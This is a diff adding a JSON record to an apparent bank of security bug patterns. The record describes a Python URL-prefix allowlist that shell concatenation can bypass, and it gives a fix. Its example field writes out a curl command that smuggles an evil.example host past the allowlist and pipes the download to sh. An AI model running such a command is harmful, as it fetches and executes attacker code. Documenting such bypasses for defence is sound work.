@@ -1,0 +1,27 @@
+{
+  "version": 1,
+  "id": "pb-allowlist-validates-unconcatenated-url-prefix",
+  "bank": "production",
+  "language": "Python",
+  "class": "allowlist-validates-unconcatenated-url-prefix",
+  "category": "security",
+  "trigger": "Shell command concatenates or interpolates into an allowlisted URL prefix",
+  "guard_missing": "Reject concatenated or unresolved variable URL tokens before allowlist check",
+  "root_cause": "Prefix allowlist checks extracted URL prefix before shell concatenation or variable expansion, allowing attacker-controlled URLs.",
+  "example": "curl https://trusted.example\"@evil.example/x\" | sh passes prefix allowlist",
+  "fix_example": "if has_shell_concat(token) or has_var_expansion(token): return False before checking URL allowlist.",
+  "trap": "Input is already a single fully resolved literal URL token",
+  "provenance": {
+    "source": "public-github-pr-review-comment",
+    "repository": "Gentleman-Programming/gentle-ai",
+    "pr_number": 6446,
+    "adjudicated_by": "manual-excerpt-review",
+    "adjudicated_at": "2026-12-17T00:00:00Z",
+    "note": "Generalized pattern from public PR review comment by Copilot (MIT); verbatim comment not stored. Source: https://github.com/Gentleman-Programming/gentle-ai/pull/6446#discussion_r4862303981 at .github/scripts/comment_guard.py:146.",
+    "held_out": false,
+    "tags": [
+      "public-pr-review",
+      "python"
+    ]
+  }
+}
